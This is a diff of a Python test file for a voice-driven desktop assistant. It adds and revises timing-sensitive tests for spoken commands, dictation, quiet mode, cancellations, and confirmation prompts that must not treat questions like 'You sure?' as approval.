-    s = fresh(); t, out = asked(s); s.pending["what"] = "Press Buy now: the total is $49.00"; says(s, "Should I press Cancel?"); hear(s, "Yes."); time.sleep(.3); open_ = not out and bool(s.pending); says(s, "Should I press Buy now?"); hear(s, "Yes, delete it."); time.sleep(.3); open_ = open_ and not out
-    hear(s, "Yes, do it."); t.join(2); return open_ and out == [True]
 def long_message_is_asked_about_shortly():      # what one agent wrote goes to another: he sees all of it, and hears where it goes and how it starts
     import words
     s = fresh(); long = "The build fails. " * 60; what = f'Send "{long}" to Billing in Codex'; q = s.question(what, "Billing"); short = s.question('Send "hello there" to Billing in Codex', "Billing")
@@ -623,9 +756,10 @@ def complaint_is_written_down():
     s = fresh(); s.data, s.outcome, s.log = Path(tempfile.mkdtemp(dir=SCRATCH)), (time.time(), "Go to home", "X is open in a new tab.", 5400), lambda *a, **k: None; s.voice.know = lambda t: None
     hear(s, "That was wrong. You should have just clicked the home button."); f = s.data / "feedback.md"; text = f.read_text("utf-8") if f.exists() else ""
     import shutil; shutil.rmtree(s.data); return "should have just clicked" in text and "Go to home" in text and "new tab" in text and text.count("\n") == 1
-def tried(result, slow=0.0):
+def tried(result, slow=0.0, busy=None):
     """A call with a worker whose quick commands come out as told. Gives what ran and what the voice was left with."""
     s = watched(); ran = []; s.desktop = Fake(current=lambda: None); s.goals, s.thinker = 0, None; s.terppilot.sent = 0
+    if busy: get = s.jobs.get; s.jobs.get = lambda *a, **k: (busy.wait(5), get(*a, **k))[1]        # a PC so busy that nobody has taken the job up yet
     def run(goal, w, n, d, talk, quick=False, second=None, head=None, late=None):
         while head:                         # as in the real one: thought about already, but nothing is done until it is certain that this was all
             goal, sure = head(goal)
@@ -637,31 +771,31 @@ def tried(result, slow=0.0):
     s.done_quietly = lambda goal, said: None; threading.Thread(target=s.work, daemon=True).start(); return s, ran
 def speaks(s, text): part(s, text); s.ear = time.perf_counter()
 def short_command_runs_before_the_voice_passes_it_on():
-    s, ran = tried(True); speaks(s, "Go to home"); time.sleep(.5); early_ = ran == [("Go to home", True)]; hand(s, "Go to home"); hear(s, "Go to home"); time.sleep(.4); return early_ and len(ran) == 1
+    s, ran = tried(True); speaks(s, "Go to home"); time.sleep(.5); early_ = ran == [("Go to home", True)]; hand(s, "Go to home"); hear(s, "Go to home"); settle(.4); return early_ and len(ran) == 1
 def passed_on_while_it_is_being_tried():
-    s, ran = tried(True, .4); speaks(s, "Go to home"); time.sleep(.3); hand(s, "Go to home"); time.sleep(.9); return ran == [("Go to home", True)]
+    s, ran = tried(True, .4); speaks(s, "Go to home"); time.sleep(.3); hand(s, "Go to home"); settle(.9); return ran == [("Go to home", True)]
 def not_for_here_goes_the_usual_way():
-    s, ran = tried(False, .3); speaks(s, "Open the sales report"); time.sleep(.25); hand(s, "Open the sales report"); time.sleep(1.2); return ran == [("Open the sales report", True), ("Open the sales report", False)]
+    s, ran = tried(False, .3); speaks(s, "Open the sales report"); time.sleep(.25); hand(s, "Open the sales report"); settle(1.2); return ran == [("Open the sales report", True), ("Open the sales report", False)]
 def same_short_command_twice():
-    s, ran = tried(True); hear(s, "Go back."); s.ear = time.perf_counter(); time.sleep(.4); hear(s, "Go back."); s.ear = time.perf_counter(); time.sleep(.4); return len(ran) == 2
+    s, ran = tried(True); hear(s, "Go back."); s.ear = time.perf_counter(); time.sleep(.4); hear(s, "Go back."); s.ear = time.perf_counter(); settle(.4); return len(ran) == 2
 def he_was_not_done_yet():
     s, ran = tried(True); part(s, "Go to"); s.ear = time.perf_counter(); time.sleep(.3); part(s, "Go to home and post good morning"); s.ear = time.perf_counter(); time.sleep(.3); return ran == []
 def short_command_and_then_some():
-    s, ran = tried(True); speaks(s, "Go to home"); time.sleep(.4); part(s, "Go to home and then post good morning"); hand(s, "Go to home and then post good morning"); time.sleep(.4); return [g for g, _ in ran] == ["Go to home", "and then post good morning"]
+    s, ran = tried(True); speaks(s, "Go to home"); time.sleep(.4); part(s, "Go to home and then post good morning"); hand(s, "Go to home and then post good morning"); settle(.4); return [g for g, _ in ran] == ["Go to home", "and then post good morning"]
 def half_a_word_is_waited_for():           # the letters of "YouTube" come in two pieces, and "you" is in the title of many a tab
-    s, ran = tried(True); speaks(s, "Go to You"); time.sleep(.25); part(s, "Go to YouTube"); s.ear = time.perf_counter(); time.sleep(.6); return ran == [("Go to YouTube", True)]
+    s, ran = tried(True); speaks(s, "Go to You"); time.sleep(.25); part(s, "Go to YouTube"); s.ear = time.perf_counter(); settle(.6); return ran == [("Go to YouTube", True)]
 def what_this_pc_has_not_heard_yet_is_waited_for():
-    s, ran = tried(True); s.ears.model = "x"; speaks(s, "Go home"); time.sleep(.2); held = ran == []; time.sleep(.4); done = ran == [("Go home", True)]
-    t, ran = tried(True); t.ears.model = "x"; speaks(t, "Go home"); time.sleep(.2); part(t, "Go home and post good morning"); t.ear = time.perf_counter(); time.sleep(.6); return held and done and ran == []
+    s, ran = tried(True); s.ears.model = "x"; a = time.perf_counter(); speaks(s, "Go home"); soon(lambda: ran); held = time.perf_counter() - a > .2; done = ran == [("Go home", True)]
+    t, ran = tried(True); t.ears.model = "x"; speaks(t, "Go home"); time.sleep(.1); part(t, "Go home and post good morning"); t.ear = time.perf_counter(); settle(.6); return held and done and ran == []
 def here(s, text, gap=2.0):
     now = time.perf_counter(); s.here(text, now - .5 if gap >= 2 else s.piece[1] + gap, now)
 def heard_here_first():                 # done from this PC's ears; the service's words and the voice's request come a second later and change nothing
     s, ran = tried(True); here(s, "Go to home."); time.sleep(.2); first_ = ran == [("Go to home.", True)]
-    part(s, "Go"); part(s, "Go to Home"); hand(s, "Go to Home"); hear(s, "Go to Home"); s.ear = time.perf_counter(); time.sleep(.5); return first_ and len(ran) == 1 and not s.unsaid()
+    part(s, "Go"); part(s, "Go to Home"); hand(s, "Go to Home"); hear(s, "Go to Home"); s.ear = time.perf_counter(); settle(.5); return first_ and len(ran) == 1 and not s.unsaid()
 def heard_here_and_a_bit_differently():
-    s, ran = tried(True); here(s, "Go to the homepage."); time.sleep(.2); hear(s, "Go to the home page"); hand(s, "Go to the home page"); s.ear = time.perf_counter(); time.sleep(.5); return len(ran) == 1 and not s.unsaid()
+    s, ran = tried(True); here(s, "Go to the homepage."); time.sleep(.2); hear(s, "Go to the home page"); hand(s, "Go to the home page"); s.ear = time.perf_counter(); settle(.5); return len(ran) == 1 and not s.unsaid()
 def heard_here_and_then_some():
-    s, ran = tried(True); here(s, "Go to home."); time.sleep(.2); part(s, "Go to home"); part(s, "Go to home and then post good morning"); hand(s, "Go to home and then post good morning"); time.sleep(.4)
+    s, ran = tried(True); here(s, "Go to home."); time.sleep(.2); part(s, "Go to home"); part(s, "Go to home and then post good morning"); hand(s, "Go to home and then post good morning"); settle(.4)
     return [g for g, _ in ran] == ["Go to home.", "and then post good morning"]
 def heard_here_twice():
     s, ran = tried(True); here(s, "Go back."); time.sleep(.2); hear(s, "Go back."); hand(s, "Go back."); here(s, "Go back."); time.sleep(.2); hear(s, "Go back."); hand(s, "Go back."); time.sleep(.3); return len(ran) == 2
@@ -682,22 +816,22 @@ def reacting_to_an_event_never_waits():     # the answer to a message comes in o
     a = time.perf_counter(); t = threading.Thread(target=v.listen, args=(v.p,), daemon=True); t.start(); t.join(3); return len(sent) == 2 and time.perf_counter() - a < 1
 def long_order_starts_before_the_voice_passes_it_on():
     s, ran = tried(True); here(s, "Add an order for Ada Lovelace, two brass gears."); time.sleep(.25); early_ = ran == []; time.sleep(.4); done = ran == [("Add an order for Ada Lovelace, two brass gears.", False)]
-    text = "Add an order for Ada Lovelace to brass gears"; part(s, text); hand(s, text); hear(s, text); s.ear = time.perf_counter(); time.sleep(.6); return early_ and done and len(ran) == 1 and not s.unsaid()
+    text = "Add an order for Ada Lovelace to brass gears"; part(s, text); hand(s, text); hear(s, text); s.ear = time.perf_counter(); settle(.6); return early_ and done and len(ran) == 1 and not s.unsaid()
 def two_spellings_of_a_number():
-    s, ran = tried(True); part(s, "Set a timer for eight"); here(s, "Set a timer for 8 seconds for the pasta."); time.sleep(.65); text = "Set a timer for eight seconds for the pasta"; hear(s, text); hand(s, text); s.ear = time.perf_counter(); time.sleep(.5)
+    s, ran = tried(True); part(s, "Set a timer for eight"); here(s, "Set a timer for 8 seconds for the pasta."); time.sleep(.65); text = "Set a timer for eight seconds for the pasta"; hear(s, text); hand(s, text); s.ear = time.perf_counter(); settle(.5)
     return ran == [("Set a timer for 8 seconds for the pasta.", False)] and not s.unsaid()
 def long_order_waits_while_he_goes_on():
-    s, ran = tried(True); here(s, "Add an order for Ada Lovelace"); s.ears.talking = True; time.sleep(.6); held = ran == []; s.ears.talking = False; here(s, "two brass gears", .4); time.sleep(.7)
+    s, ran = tried(True); here(s, "Add an order for Ada Lovelace"); s.ears.talking = True; time.sleep(.6); held = ran == []; s.ears.talking = False; here(s, "two brass gears", .4); settle(.7)
     return held and ran == [("Add an order for Ada Lovelace two brass gears", False)]
 def voice_was_faster_with_a_long_order():
-    s, ran = tried(True); here(s, "Add an order for Ada"); text = "Add an order for Ada"; part(s, text); hand(s, text); time.sleep(.8); return len(ran) == 1
+    s, ran = tried(True); here(s, "Add an order for Ada"); text = "Add an order for Ada"; part(s, text); hand(s, text); settle(.8); return len(ran) == 1
 def remark_after_the_deed():
     s, ran = tried(True); here(s, "Go to Hacker News."); time.sleep(.2); hear(s, "Go to Hacker News. There is already a tab open."); hand(s, "already a tab open."); time.sleep(.3); one = len(ran) == 1
     hear(s, "What's the top story?"); hand(s, "What's the top story?"); time.sleep(.3); return one and len(ran) == 2
 def complaint_is_not_a_request():
     import words
     s = fresh(); s.complaint = lambda t: None; hear(s, "That was wrong. You should have just clicked the home button."); hand(s, "You should have just clicked the home button."); nothing = s.jobs.empty()
-    hear(s, "That was wrong, go back"); hand(s, "That was wrong, go back"); return nothing and s.jobs.qsize() == 1 and not words.only_complaint("That's not what I asked for. Open Discord")
+    hear(s, "That was wrong, go back"); hand(s, "That was wrong, go back"); return nothing and s.jobs.qsize() == 1 and not words.only_complaint("That's not what I asked for. Open Discord") and not words.only_complaint("That's wrong, it should be forty") and not words.only_complaint("Find the mistake in this") and words.called_off("My mistake, never mind") == ""
 def heard_here_stops_at_once():
     s = fresh(); s.active = "job"; here(s, "Stop."); idle = fresh(); here(idle, "Stop."); return s.terppilot.halted and not idle.terppilot.halted
 def heard_here_is_no_yes():             # approvals wait for the voice service's words, after the question was heard
@@ -766,11 +900,103 @@ def quiet_still_works_and_shows():
     s, ran, _ = moded(); here(s, "Be quiet but keep doing what I say, I'm on a call."); was = s.mode; s.tell("Max won."); here(s, "Go to home."); time.sleep(.3)
     shown = any(m.get("t") == "saying" and m["text"] == "Max won." for m in s.pushed); here(s, "You can talk again."); return was == "hush" and shown and not s.told and [g for g, _ in ran] == ["Go to home."] and s.mode == ""
 def yes_counts_while_quiet():
-    s, ran, _ = moded(); here(s, "Quiet mode."); t, out = asked(s); hear(s, "Yes."); t.join(2); return out == [True]
+    s, ran, _ = moded(); here(s, "Quiet mode."); t, out = asked(s); time.sleep(s.pending["reads"]); hear(s, "Yes."); t.join(2); return out == [True]
+def quiet_and_more_is_no_yes():
+    """What stands behind "be quiet and" is done, but it is no yes to a question that waits. A stop there still counts."""
+    def says_it(text, quiet=False, alone=True):          # alone: with this PC's own ears, else with the live voice
+        s, ran, _ = moded(); s.alone, s.mode = alone, "hush" if quiet else ""; t, out = asked(s); now = time.perf_counter(); s.pending["put"] = now - 9
+        s.voice.hush, s.voice.go_on, s.ears.peak = lambda: None, lambda: None, 0.0
+        (s.turn_here if alone else s.here)(text, now - .5, now); time.sleep(.3); got = list(out); s.answer(False, "test"); t.join(2); return got
+    let = [says_it(x, x[0] == "Y", a) for x in ("Be quiet and delete it.", "Stop talking and delete it now.", "Be quiet and send it.", "You can talk again and delete it.") for a in (True, False)]
+    s, ran, _ = moded(); here(s, "Be quiet and go to home."); time.sleep(.3)
+    plain, no, open_ = says_it("Delete it."), says_it("Be quiet and cancel that."), says_it("Be quiet and don't delete it.")
+    return let == [[]] * 8 and plain == [True] and no == [False] and open_ != [True] and s.mode == "hush" and [g.strip(".").lower() for g, _ in ran] == ["go to home"] or print("   ", let, plain, no, open_, ran)
+def quiet_and_a_request_beside_a_question_that_waits():
+    """"Be quiet and go to home" while it asks something that can wait, like whether the call goes on: the request runs, and nobody said yes."""
+    def says_it(text, how):
+        s, ran, _ = moded(); s.alone, out, gone = how == "ears", [], threading.Event(); s.voice.hush, s.voice.go_on, s.ears.peak = lambda: None, lambda: None, 0.0
+        t = threading.Thread(target=lambda: out.append(s.wanted("Delete order", "Standing mat", gone=gone, once=True)), daemon=True); t.start()
+        while not s.pending: time.sleep(.001)
+        now = time.perf_counter(); s.pending["put"] = now - 9; asked_ = []; s.errand = lambda text, *a, **k: asked_.append(text) or dict(status="done")
+        s.written(text) if how == "typed" else s.turn_here(text, now - .5, now)
+        time.sleep(.3); later = not s.pending; wants = asked_ + [g for g, _ in ran] + [x for x in [s.piece[0]] if x]; gone.set(); s.answer(False, "test"); t.join(2); return later, list(dict.fromkeys(x.strip(".").lower() for x in wants)), out
+    got = [says_it("Be quiet and go to home.", x) for x in ("ears", "typed")] + [says_it("Be quiet and delete it.", "ears")]
+    return got[0] == (True, ["go to home"], [None]) and got[1][1:] == (["go to home"], [None]) and got[2] == (False, [], [None]) or print("   ", got)
 def dictation_types_and_ends():
-    s, ran, page = moded(); here(s, "Just type everything I say till I say done.")
-    for t in ("Delete the old one.", "Um, new line, open YouTube tomorrow.", "Send it to Sam.", "Scratch that."): here(s, t); hear(s, t); hand(s, t)
-    here(s, "Done."); hear(s, "Done."); time.sleep(.2); return page.text == "Delete the old one.\nopen YouTube tomorrow." and s.mode == "" and not ran and s.jobs.empty()
+    import dictate
+    def typed(untouched):               # whether somebody moves the real mouse of this PC right now must not decide it: then the last sentence stays, as it should, and the test failed
+        s, ran, page = moded(); was, dictate.Box.untouched = dictate.Box.untouched, lambda box: untouched
+        try:
+            here(s, "Just type everything I say till I say done.")
+            for t in ("Delete the old one.", "Um, new line, open YouTube tomorrow.", "Send it to Sam.", "Scratch that."): here(s, t); hear(s, t); hand(s, t)
+            here(s, "Done."); hear(s, "Done."); time.sleep(.2); return page.text if s.mode == "" and not ran and s.jobs.empty() else None
+        finally: dictate.Box.untouched = was
+    return (typed(True), typed(False)) == ("Delete the old one.\nopen YouTube tomorrow.", "Delete the old one.\nopen YouTube tomorrow. Send it to Sam.")
+def dictation_opens_once():
+    import io
+    said = "Type what I say: Open the Canary folder."
+    for early in (True, False):
+        s, p = fresh(), Page()
+        s.desktop, s.terppilot.risk = Fake(current=lambda: p), lambda step, w: None
+        s.ears.best, s.file, s.log = True, io.StringIO(), Session.log.__get__(s)
+        if early:
+            hear(s, said); hand(s, said)
+            if s.dictation.on or p.text or not s.jobs.empty(): return False
+        here(s, said)
+        if s.mode != "dictate" or p.text != "Open the Canary folder.": return False
+        hear(s, said); hand(s, said); here(s, "Done.")
+        hear(s, said); hand(s, said)               # even when the service repeats it after he is done
+        if s.mode or not s.jobs.empty() or s.sure_of() or "Canary" in s.file.getvalue() + str(s.recent): return False
+        kept = []; s.passed_on = kept.append
+        s.on_voice("handoff", dict(id="next", text="Go home.", talk=[("user", said), ("assistant", "Ready."), ("user", "Go home.")]))
+        if kept[0]["talk"] != [("assistant", "Ready."), ("user", "Go home.")]: return False
+    return True
+def dictation_passed_on_in_pieces():
+    """A late request can have just the words that were dictated, without the opening."""
+    import io, voice
+    s, p, got = fresh(), Page(), []
+    s.desktop, s.terppilot.risk = Fake(current=lambda: p), lambda step, w: None
+    s.file, s.log, s.passed_on = io.StringIO(), Session.log.__get__(s), got.append
+    v = voice.Voice(s.on_voice)            # just the event decoder, no connection
+    def request(which, line, *talk):
+        v.realtime("itemAdded", dict(item=dict(type="handoff_request", handoff_id=which, input_transcript=line,
+                   active_transcript=[dict(role=who, text=text) for who, text in talk])))
+    body = "Open the Canary folder."
+    said = "Type what I say: " + body
+    request("first", body, ("user", said))
+    request("short", "Canary folder", ("user", said), ("assistant", "Ready."))
+    here(s, said)
+    if p.text != body or s.mode != "dictate": return False
+    v.realtime("transcript/delta", dict(role="user", delta="Send Canary"))
+    s.dictation.drop()
+    part = "Send Canary the note."
+    request("early", part, ("user", part))      # after he let go but before the final words
+    v.realtime("transcript/done", dict(role="user", text=part))
+    request("late", part, ("user", part))
+    if got or not s.jobs.empty() or "canary" in (s.file.getvalue() + str((s.traced, s.raw, s.turn, s.recent, s.kept))).lower(): return False
+    before, ready, now = ("user", "Keep the folder open."), ("assistant", "Ready."), ("user", "Go home.")
+    request("next", now[1], before, ready, ("user", said), ("user", part), now)
+    if len(got) != 1 or got.pop()["talk"] != [before, ready, now]: return False
+    # He really did repeat the same words. Allow the new one, never the earlier request again.
+    v.realtime("transcript/done", dict(role="user", text=part))
+    request("late", part, ("user", part))
+    request("new", part, ("user", part), ready, ("user", part))
+    if s.quiet: s.quiet.cancel()
+    return len(got) == 1 and got[0]["id"] == "new" and got[0]["talk"] == [ready, ("user", part)]
+def dictation_cannot_answer():
+    s = fresh()
+    s.mode = "dictate"
+    part(s, "Yes")
+    s.mode = ""
+    t, out = asked(s)
+    try:
+        s.pending["put"] = time.perf_counter() - 5
+        s.on_voice("heard", dict(text="Yes.", final=True))
+        hand(s, "Yes.")
+        return bool(s.pending) and not out and not s.recent and s.jobs.empty()
+    finally:
+        s.answer(False, "test")
+        t.join(2)
 def no_dictation_into_a_terminal():
     s, ran, page = moded("Type in the terminal"); here(s, "Start dictating."); return s.mode == "" and page.text == ""
 
@@ -778,21 +1004,58 @@ def soon(there, most=8.0):
     end = time.perf_counter() + most
     while not there() and time.perf_counter() < end: time.sleep(.02)
 def advice_goes_to_the_thinker():       # the live voice likes to answer these itself; on 2026-12-22 it did so four times out of four
-    s, ran = tried(True); s.voice.kind, facts = "chatgpt", []; s.voice.know = facts.append
-    here(s, "I never have time to edit my videos."); soon(s.jobs.empty); here(s, "Should I hire an editor?", 1.0); soon(lambda: facts); early = not ran and len(facts) == 1; here(s, "or build an AI pipeline first.", 1.0); soon(lambda: ran); time.sleep(.3)        # not a fixed wait: on a busy PC that is too short for one and too long for the other
+    for _ in range(6):                  # he goes on before the app stops waiting for more. A PC that holds these calls up longer than that makes another talk of it, so then it is done again
+        s, ran = tried(True); s.voice.kind, facts = "chatgpt", []; s.voice.know = facts.append
+        a = time.perf_counter(); here(s, "I never have time to edit my videos."); soon(s.jobs.empty); b = time.perf_counter(); here(s, "Should I hire an editor?", 1.0); soon(lambda: facts); early = not ran and len(facts) == 1
+        if not facts or b - a < .3 and time.perf_counter() - b < 1: break
+    here(s, "or build an AI pipeline first.", 1.0); soon(lambda: ran); time.sleep(.3)        # not a fixed wait: on a busy PC that is too short for one and too long for the other
     small = tried(True)[0]; small.voice.kind, other = "chatgpt", []; small.voice.know = other.append; here(small, "How is it going with you today?")
     return early and len(facts) == 1 and [g for g, _ in ran] == ["I never have time to edit my videos. Should I hire an editor? or build an AI pipeline first."] and not other
+def advice_while_the_first_half_is_not_taken_up():      # on a busy PC the second half was put aside, and nobody came back to it (2026-12-23)
+    free = threading.Event(); s, ran = tried(True, busy=free); s.voice.kind, facts = "chatgpt", []; s.voice.know = facts.append
+    here(s, "I never have time to edit my videos."); waits = not s.jobs.empty(); here(s, "Should I hire an editor?", 1.0); told = len(facts) == 1; free.set(); soon(lambda: ran)
+    return waits and told and [g for g, _ in ran] == ["I never have time to edit my videos. Should I hire an editor?"]
 def a_fact_for_the_voice_never_waits():     # it once waited for an answer that only the thread it held up could read: 25 s of nothing
     import voice; v = voice.Voice(lambda *a: None); sent = []; v.live, v.thread, v.p, v.send = True, "t", 1, sent.append
     a = time.perf_counter(); v.know("a fact"); quick = time.perf_counter() - a < .1 and len(sent) == 1
     def closed(m): raise OSError("closed")
     v.send = closed; v.know("another"); return quick
 
+def talk_right_after_silent_waits_for_the_voice():     # both connected at once, and 25 s later the first one, which had given up, ended the call of the second
+    import silent
+    s, calls, up = fresh(), [], threading.Event(); s.door, s.timers, was, silent.on = threading.Lock(), Fake(poke=0), silent.on, False
+    s.voice.lost, s.voice.connect = lambda e: "up" not in calls, lambda: (calls.append("connect"), up.wait(5), calls.append("up")); s.finish, s.open = lambda *a, **k: None, lambda *a: calls.append("talk")
+    try:
+        one = threading.Thread(target=s.silence, daemon=True); one.start(); waits(lambda: calls, 3); two = threading.Thread(target=s.start, args=("offer", None), daemon=True); two.start(); time.sleep(.2); up.set(); one.join(3); two.join(3)
+        s.silence(); return calls == ["connect", "up", "talk"] or print("   ", calls)
+    finally: silent.on = was
+def a_voice_that_gave_up_ends_only_its_own():
+    import chatgpt, voice
+    def tries(newer):
+        v = voice.Voice(lambda *a: None); v.live, ended, first = True, [], Fake(stdout=[]); v.rpc, v.send, v.listen, v.end = lambda *a: {}, lambda m: None, lambda p: None, ended.append
+        def gives_up(rpc):
+            if newer: v.p = newer
+            raise RuntimeError("account/read: no answer")
+        kept = chatgpt.account, chatgpt.app_server, chatgpt.checked; chatgpt.account, chatgpt.app_server, chatgpt.checked = lambda: None, lambda: first, gives_up
+        try: v.connect()
+        except RuntimeError: return ended == [first], v.live
+        finally: chatgpt.account, chatgpt.app_server, chatgpt.checked = kept
+    return tries(None) == (True, False) and tries(Fake()) == (True, True)
+
+def a_stop_is_heard_while_the_ears_write():        # they put a new phrase in while it looked through the old ones: an error, and the stop was never carried out
+    import app
+    s, now, real = fresh(), time.perf_counter(), words.quiets; s.traced.extend([(now, ["one"], True), (now, ["two"], True)])
+    def quiets(text): s.traced.append((now, ["three"], True)); return real(text)
+    app.words.quiets = quiets
+    try: return s.was_played("stop") is False
+    except RuntimeError as e: print("   ", e)
+    finally: app.words.quiets = real
+
 def two_things():        # the first of the two was taken for chatter, and only the second was done
-    s, ran = tried(True); here(s, "Two things. One, go mute the radio."); soon(s.jobs.empty); here(s, "And then open my notes.", .4); time.sleep(.9)
+    s, ran = tried(True); here(s, "Two things. One, go mute the radio."); soon(s.jobs.empty); here(s, "And then open my notes.", .4); settle(.9)
     return [g for g, _ in ran] == ["Two things. One, go mute the radio. And then open my notes."]
 def the_rest_is_still_to_come():        # "search in the search box for some..." searched for "box for some"
-    s, ran = tried(True); here(s, "Can you search in the search box for some..."); time.sleep(.8); return not ran and s.jobs.empty()
+    s, ran = tried(True); here(s, "Can you search in the search box for some..."); settle(.8); return not ran and s.jobs.empty()
 def press_is_an_order():        # the voice only talked about it, and nobody pressed anything
     s = fresh(); hear(s, "Press the archive tab instead"); s.closed = s.wrote = time.perf_counter() - 2; return s.overdue() == "Press the archive tab instead"
 def thinks_then_draws():        # "look at this picture and draw me a diagram of it": the thinker answered that it cannot draw
@@ -802,7 +1065,7 @@ def thinks_then_draws():        # "look at this picture and draw me a diagram of
     return r["status"] == "done" and "Four bosses" in drew[0]["diagram"] and len(drew) == 1 and plain["say"] == "Yes."
 def said_like_news_but_meant_as_a_change():       # "Priya actually wants five of those" is no command by its words, and the live voice then only chatted about it
     s, ran = tried(True); here(s, "Priya actually wants five of those mats."); time.sleep(.9)
-    t, other = tried(True); here(t, "My mom wants a new phone."); here(t, "I want five minutes of quiet."); time.sleep(.9)
+    t, other = tried(True); here(t, "My mom wants a new phone."); here(t, "I want five minutes of quiet."); settle(.9)
     return [g for g, _ in ran] == ["Priya actually wants five of those mats."] and not other
 def half_a_second_version_replaces_nothing():       # "No wait. Make that 4." once became "three no wait make that"
     clean = words.clean; said = clean("No wait. Make that 4.")
@@ -861,7 +1124,7 @@ def question_after_an_order_is_what_runs():         # the order ran a second tim
         s, did = working("nothing"); spoken(s, (0, first), (gap, then)); time.sleep(1); ran = [words.clean(g) for g, _ in did]; return ran == [words.clean(first), words.clean(then)] or ran
     return together([(*p, 2.5) for p in PAIRS] + [(*PAIRS[1], 9.0)], one)
 def words_after_a_pause_do_not_run_the_first_ones_again():
-    s, did = working("nothing", think=.8); spoken(s, (0, "Put on Golden Hour."), (1.3, "by the brass band."), closes=False); time.sleep(1.5); return [g for g, _ in did].count("Put on Golden Hour.") == 1
+    s, did = working("nothing", think=.8); spoken(s, (0, "Put on Golden Hour."), (1.3, "by the brass band."), closes=False); settle(1.5); return [g for g, _ in did].count("Put on Golden Hour.") == 1
 def planned():
     """A call with the planner itself. The model is a stand-in that presses for what it is told the goal is, twenty times for the form. Gives what was pressed for and what was told."""
     import json as j, re, pilot as L
@@ -882,7 +1145,7 @@ def planned():
     s.terppilot, s.desktop, s.tell = l, Fake(describe=lambda w: "", current=lambda: w, has=lambda n: False), told.append; return s, pressed_, told
 def order_is_pressed_once_with_the_real_planner():
     def one(first, then):
-        s, pressed_, told = planned(); spoken(s, (0, first), (2.5, then)); time.sleep(1.2); return len(pressed_) == 1 and any(then.rstrip("?.") in t for t in told) or (pressed_, told)
+        s, pressed_, told = planned(); spoken(s, (0, first), (2.5, then)); settle(1.2); return len(pressed_) == 1 and any(then.rstrip("?.") in t for t in told) or (pressed_, told)
     return together(PAIRS[:3], one)
 FORM = "Fill in the whole form with the customer details."
 def cancel_reaches_the_real_planner():
@@ -892,7 +1155,7 @@ def new_order_ends_the_old_one():
     """"Cancel that and go home" while it works: the old request ends, the new one runs once, and nobody writes its words down in time to end that one as well."""
     def one(text, want, ears, lag):
         s, did = working(); s.speaking = False; end = spoken(s, (0, FORM), (1.5, text), ears=ears, lag=lag); time.sleep(1.6); ran = [words.clean(g) for g, _ in did]
-        halt = next((t for g, t in did if g == "stopped"), 99e9) - end; begun = did[-1][1] - end
+        halt = next((t for g, t in did if g == "stopped"), 99e9) - end; begun = (did or [("", 99e9)])[-1][1] - end
         return ran == [words.clean(FORM), ["stopped"], words.clean(want)] and halt < (.5 if ears else lag + .3) and begun < (1 if ears else lag + 1.5) or (ran, round(halt, 2), round(begun, 2))
     said = (("Cancel that and go to home.", "go to home"), ("Never mind, go back.", "go back"), ("Actually, open the calculator instead.", "open the calculator"), ("No, forget the form. Go to home.", "Go to home."), ("Scratch that, add an order for a lamp.", "add an order for a lamp"))
     return together([(*x, True, lag) for x in said for lag in (.4, .9, 1.4)] + [(*x, False, .5) for x in said], one)
@@ -902,7 +1165,7 @@ def cancel_and_the_new_order_in_two_breaths():
     return together([(gap, closes, new) for gap in (.5, 1.2) for closes in (True, False) for new in ("Go to the first tab.", "Print the list.")], one)
 def order_without_a_cancel_waits_its_turn():
     def one(text, ears=True):
-        s, did = working(takes=4.0); spoken(s, (0, FORM), (1.0, text), ears=ears); early_ = [g for g, _ in did]; time.sleep(3.2); return early_ == [FORM] and [g for g, _ in did][:1] == [FORM] and "stopped" not in [g for g, _ in did] and len(did) == 2 or [g for g, _ in did]
+        s, did = working(takes=4.0); spoken(s, (0, FORM), (1.0, text), ears=ears); early_ = [g for g, _ in did]; settle(3.2); return early_ == [FORM] and [g for g, _ in did][:1] == [FORM] and "stopped" not in [g for g, _ in did] and len(did) == 2 or [g for g, _ in did]
     return together([(x,) for x in ("Go to home.", "Cancel the order for Priya.", "Cancel the order for Priya and go home.", "Stop the music and open my notes.", "Write never mind, go back to bed to Sam.", "Never mind the noise and add a lamp.", "Actually, make it six instead.",
                                     "Actually, tell Sam I come on Friday instead.", "No, delete the lamp order.", "Remind me to cancel that and call Ada.", "Never mind, keep going.")] + [("Never mind, keep going.", False), ("Never mind, don't stop.", False)], one)      # written down word by word, so "never mind, keep" comes first
 def cancel_is_told_from_content():
@@ -916,9 +1179,9 @@ def stop_said_more_than_once():
 def cancel_in_a_message_with_the_local_voice():        # he only took a breath, and it is thinking already
     s, did = working(); s.alone, s.voice.hush, s.voice.go_on, s.ears.level, s.ears.peak = True, lambda: None, lambda: None, 1.0, 0.0; s.mode, s.speaking = "", False
     def say(text): now = time.perf_counter(); s.takes_turn(text, now - .3, now)
-    say("Write to Sam that"); time.sleep(.5); say("never mind, he can come."); time.sleep(3.5); return [g for g, _ in did] == ["Write to Sam that never mind, he can come."] or print("   ", did)
+    say("Write to Sam that"); time.sleep(.5); say("never mind, he can come."); settle(3.5); return [g for g, _ in did] == ["Write to Sam that never mind, he can come."] or print("   ", did)
 def cancel_in_a_message_after_a_pause():         # passed on already, and still a message he goes on with
-    def one(ears): s, did = working("Sam", takes=5.0); spoken(s, (0, "Write to Sam that"), (2.3, "never mind, he can come"), ears=ears); time.sleep(1.5); return len(did) == 1 or did
+    def one(ears): s, did = working("Sam", takes=12.0); spoken(s, (0, "Write to Sam that"), (2.3, "never mind, he can come"), ears=ears); settle(1.5); return len(did) == 1 or did
     return together([(True,), (False,)], one)
 def cancel_in_other_languages():
     import tongue
@@ -937,7 +1200,7 @@ def his(s):
 def a_question_of_his_is_no_yes():         # "You sure?" deleted the order
     asks, yes, no = ("You sure?", "You sure", "Uh, you sure about that?", "Wait, are you sure?", "Delete it?", "Send it now?", "Yes?", "Sure?", "Do it?", "Yes, do it, okay?"), ("Yes.", "Sure.", "Thank you, sure.", "Yeah, delete it.", "Do it."), ("No?", "You sure? No!", "Don't send it?", "Wait, no.")
     if wrong := [t for some, want in ((asks, None), (yes, True), (no, False)) for t in some if words.verdict(t) is not want]: return print("   ", wrong)
-    def one(text): s = fresh(); t, out = asked(s); says(s, "Delete the standing mat?"); part(s, text); time.sleep(.9); hear(s, text); open_ = not out and bool(s.pending); hear(s, "Yes, do it."); t.join(2); return open_ and out == [True]
+    def one(text): s = fresh(); t, out = asked(s); says(s, "Delete the standing mat?"); part(s, text); settle(.9); hear(s, text); open_ = not out and bool(s.pending); hear(s, "Yes, do it."); t.join(2); return open_ and out == [True]
     return together([(t,) for t in ("You sure?", "Delete it?", "Sure?")], one)
